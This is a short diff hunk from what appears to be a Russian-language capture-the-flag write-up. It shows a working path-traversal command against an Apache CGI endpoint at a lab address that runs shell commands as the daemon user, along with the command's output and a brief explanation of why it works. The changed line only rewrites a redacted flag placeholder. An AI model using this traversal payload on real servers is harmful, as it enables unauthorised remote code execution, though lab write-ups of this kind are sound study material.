@@ -152,7 +152,7 @@ curl -s --path-as-is -X POST \
   'http://10.124.1.232/cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh' \
   -d 'echo Content-Type: text/plain; echo; id; /home/rceflag'
 # -> uid=1(daemon) gid=1(daemon) groups=1(daemon)
-# -> <FLAG web-10 - redacted>
+# -> <FLAG web-10 — см. _SPRINT/.ai-out/flags.txt>
 ```
 Причина: traversal выводит на `/bin/sh` как CGI-скрипт, а Apache запускает его только
 на `POST` (тело уходит в stdin CGI). Первые `echo Content-Type: text/plain; echo;` —
